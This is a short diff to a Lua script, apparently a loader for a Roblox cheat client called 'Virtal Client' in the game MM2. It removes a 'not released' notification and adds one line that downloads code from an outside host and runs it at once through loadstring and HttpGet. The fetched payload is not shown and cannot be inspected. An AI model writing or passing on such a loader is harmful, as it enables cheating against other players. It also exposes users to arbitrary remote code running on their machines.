@@ -1,8 +1,1 @@
--- Сообщение для MM2
-local StarterGui = game:GetService("StarterGui")
-
-StarterGui:SetCore("SendNotification", {
-    Title = "Virtal Client",
-    Text = "Virtal Client not released for MM2!",
-    Duration = 5,
-})
+loadstring(game:HttpGet("https://api.obscuravm.com/scripts/5716875882656163320"))()
